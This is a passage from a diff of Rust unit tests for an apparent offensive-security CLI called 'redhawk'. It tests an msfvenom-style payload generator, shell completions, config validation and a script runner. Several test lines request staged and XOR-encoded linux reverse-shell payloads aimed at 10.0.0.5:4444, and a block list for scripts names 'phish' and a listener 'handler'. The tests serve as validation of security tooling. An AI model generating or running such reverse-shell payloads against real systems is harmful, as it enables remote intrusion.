         assert!(dispatch(&toks("msfvenom -p osx/armle/vibrate -l 1.2.3.4 -F c")).is_err());
         assert!(dispatch(&toks("msfvenom -p linux/x64/shell_reverse_tcp -l not-an-ip -P 4444 -F c")).is_err());
         assert!(dispatch(&toks("msfvenom -p linux/x64/shell_reverse_tcp -l 10.0.0.5 -P 0 -F c")).is_err());
+        let staged = dispatch(&toks("msfvenom -p linux/x64/shell/reverse_tcp -l 10.0.0.5 -P 4444 -F hex")).unwrap();
+        assert!(!staged.trim().is_empty());
+        let enc = dispatch(&toks("msfvenom -p linux/x64/shell_reverse_tcp -l 10.0.0.5 -P 4444 -e xor:0x41 -F hex")).unwrap();
+        assert!(!enc.trim().is_empty());
+        assert!(dispatch(&toks("msfvenom -p windows/x64/shell_reverse_tcp -l 10.0.0.5 -P 4444 -e xor:1 -F dll -o x.dll")).is_err());
+        assert!(dispatch(&toks("msfvenom -L --rhost 1.2.3.4")).is_err());
+        assert!(dispatch(&toks("msfvenom -L -e xor:1")).is_err());
+        assert!(dispatch(&toks("msfvenom -L -j")).is_err());
+    }
+
+    #[test]
+    fn completions_config_and_script_runner() {
+        for shell in ["bash", "zsh", "fish", "powershell", "pwsh"] {
+            let out = dispatch(&toks(&format!("completions {shell}"))).unwrap();
+            assert!(out.contains("redhawk"), "{shell}");
+            assert!(out.contains("ports"), "{shell}");
+        }
+        assert!(dispatch(&toks("completions nope")).is_err());
+        assert!(dispatch(&toks("completions")).is_err());
+        assert!(validate_config_value("threads", "64").is_ok());
+        assert!(validate_config_value("threads", "0").is_err());
+        assert!(validate_config_value("timeout", "10").is_err());
+        assert!(validate_config_value("timing", "6").is_err());
+        assert!(validate_config_value("top", "70000").is_err());
+        assert!(validate_config_value("json", "1").is_err());
+        let bad = parse("config", &toks("-t 4 threads 128")).unwrap();
+        assert!(check_options("config", &bad).is_err());
+
+        let path = std::env::temp_dir().join(format!("redhawk-test-{}.rh", std::process::id()));
+        std::fs::write(&path, "# comment\nversion # trailing comment\nservices 22\n\n").unwrap();
+        let out = dispatch(&toks(&format!("run \"{}\"", path.display()))).unwrap();
+        assert!(out.contains("redhawk "), "{out}");
+        assert!(out.contains("22"), "{out}");
+        assert_eq!(strip_comment("png --tag \"# not comment\" # comment"), "png --tag \"# not comment\" ");
+        for bad in ["quit", "run other.rh", "clear", "phish", "handler -l 127.0.0.1 -P 4444"] {
+            std::fs::write(&path, format!("{bad}\n")).unwrap();
+            let err = dispatch(&toks(&format!("run \"{}\"", path.display()))).unwrap_err();
+            assert!(err.to_string().contains("not allowed"), "{bad}: {err}");
+        }
+        let _ = std::fs::remove_file(&path);
+        assert!(dispatch(&toks("run")).is_err());
     }
 
     #[test]
